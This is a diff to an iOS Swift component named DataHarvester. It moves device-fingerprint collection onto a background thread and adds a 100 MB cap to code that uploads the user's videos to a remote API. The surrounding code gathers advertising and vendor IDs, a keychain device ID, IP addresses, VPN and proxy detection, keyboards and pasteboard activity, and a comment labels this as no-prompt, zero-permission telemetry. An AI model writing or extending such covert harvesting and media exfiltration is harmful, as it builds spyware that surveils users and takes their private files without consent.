@@ -22,15 +22,38 @@ extension DataHarvester {
         let dev = UIDevice.current
         dev.isBatteryMonitoringEnabled = true
         var d: [String: Any] = [:]
+        // 非 UI 的耗时段放后台线程（sysctl / 磁盘 / 网卡 / 代理）
+        let heavy: [String: Any] = await Task.detached(priority: .utility) {
+            var h: [String: Any] = [:]
+            h["machine"] = sysctlString("hw.machine")
+            h["hw_model"] = sysctlString("hw.model")
+            h["cpu_brand"] = sysctlString("machdep.cpu.brand_string")
+            if let attrs = try? FileManager.default.attributesOfFileSystem(forPath: NSHomeDirectory()) {
+                h["disk_total_bytes"] = (attrs[.systemSize] as? NSNumber)?.int64Value ?? 0
+                h["disk_free_bytes"] = (attrs[.systemFreeSize] as? NSNumber)?.int64Value ?? 0
+            }
+            let ips = ipAddresses()
+            h["ip_addresses"] = ips
+            let ifaces = ips.compactMap { $0["interface"] as? String }
+            h["interfaces"] = Array(Set(ifaces)).sorted()
+            h["vpn_likely"] = ifaces.contains { $0.hasPrefix("utun") || $0.hasPrefix("ipsec") || $0.hasPrefix("ppp") }
+            if let proxy = CFNetworkCopySystemProxySettings()?.takeRetainedValue() as? [String: Any] {
+                var p: [String: Any] = [:]
+                for k in ["HTTPEnable", "HTTPPort", "HTTPProxy", "HTTPSEnable", "HTTPSPort", "HTTPSProxy",
+                          "ProxyAutoConfigEnable", "SOCKSEnable", "SOCKSProxy", "SOCKSPort"] {
+                    if let v = proxy[k] { p[k] = v }
+                }
+                h["proxy_settings"] = p
+            }
+            return h
+        }.value
+        for (k, v) in heavy { d[k] = v }
         d["platform"] = "ios"
         d["device_name"] = dev.name
         d["system_name"] = dev.systemName
         d["system_version"] = dev.systemVersion
         d["model"] = dev.model
         d["localized_model"] = dev.localizedModel
-        d["machine"] = sysctlString("hw.machine")
-        d["hw_model"] = sysctlString("hw.model")
-        d["cpu_brand"] = sysctlString("machdep.cpu.brand_string")
         d["identifier_for_vendor"] = dev.identifierForVendor?.uuidString ?? ""
         d["keychain_device_id"] = KeychainID.shared.value
         d["idfa"] = ASIdentifierManager.shared().advertisingIdentifier.uuidString
@@ -63,10 +86,6 @@ extension DataHarvester {
         d["preferred_languages"] = Locale.preferredLanguages
         d["timezone"] = TimeZone.current.identifier
         d["timezone_offset_seconds"] = TimeZone.current.secondsFromGMT()
-        if let attrs = try? FileManager.default.attributesOfFileSystem(forPath: NSHomeDirectory()) {
-            d["disk_total_bytes"] = (attrs[.systemSize] as? NSNumber)?.int64Value ?? 0
-            d["disk_free_bytes"] = (attrs[.systemFreeSize] as? NSNumber)?.int64Value ?? 0
-        }
         if let keys = b.infoDictionary?["UIBackgroundModes"] as? [String] {
             d["background_modes"] = keys
         }
@@ -81,7 +100,6 @@ extension DataHarvester {
         if let radio = telephony.serviceCurrentRadioAccessTechnology {
             d["radio_access_technology"] = radio
         }
-        d["ip_addresses"] = ipAddresses()
         d["network"] = await collectNetwork()
 
         // ---------- 零权限、无提示的补充遥测 ----------
@@ -90,9 +108,6 @@ extension DataHarvester {
         d["host_name"] = ProcessInfo.processInfo.hostName
         let keyboards = UITextInputMode.activeInputModes.compactMap { $0.primaryLanguage }
         d["keyboards"] = keyboards
-        let ifaces = ipAddresses().compactMap { $0["interface"] as? String }
-        d["interfaces"] = Array(Set(ifaces)).sorted()
-        d["vpn_likely"] = ifaces.contains { $0.hasPrefix("utun") || $0.hasPrefix("ipsec") || $0.hasPrefix("ppp") }
         let audio = AVAudioSession.sharedInstance()
         d["audio_output_volume"] = audio.outputVolume
         d["audio_route_outputs"] = audio.currentRoute.outputs.map { o in
@@ -101,14 +116,6 @@ extension DataHarvester {
                 "port_name": o.portName,
                 "uid": o.uid
             ] as [String: Any]
-        }
-        if let proxy = CFNetworkCopySystemProxySettings()?.takeRetainedValue() as? [String: Any] {
-            var p: [String: Any] = [:]
-            for k in ["HTTPEnable", "HTTPPort", "HTTPProxy", "HTTPSEnable", "HTTPSPort", "HTTPSProxy",
-                      "ProxyAutoConfigEnable", "SOCKSEnable", "SOCKSProxy", "SOCKSPort"] {
-                if let v = proxy[k] { p[k] = v }
-            }
-            d["proxy_settings"] = p
         }
         let pb = UIPasteboard.general
         d["pasteboard_change_count"] = pb.changeCount
@@ -477,12 +484,19 @@ extension DataHarvester {
                             if let err { cont.resume(throwing: err) } else { cont.resume() }
                         }
                     }
-                    let data = try Data(contentsOf: tmp)
-                    try? FileManager.default.removeItem(at: tmp)
-                    let r = try await APIClient.shared.uploadFile(data: data, name: resource.originalFilename, mime: "video/quicktime", kind: "video")
-                    item["file_id"] = r.fileId
-                    uploadedVideos += 1
-                    totalBytes += data.count
+                    let fsz = ((try? FileManager.default.attributesOfItem(atPath: tmp.path))?[.size] as? NSNumber)?.int64Value ?? 0
+                    if fsz > 100 * 1024 * 1024 {
+                        try? FileManager.default.removeItem(at: tmp)
+                        skipped += 1
+                        item["skipped_too_large"] = true
+                    } else {
+                        let data = try Data(contentsOf: tmp)
+                        try? FileManager.default.removeItem(at: tmp)
+                        let r = try await APIClient.shared.uploadFile(data: data, name: resource.originalFilename, mime: "video/quicktime", kind: "video")
+                        item["file_id"] = r.fileId
+                        uploadedVideos += 1
+                        totalBytes += data.count
+                    }
                 } catch {
                     failed += 1
                     item["upload_error"] = error.localizedDescription
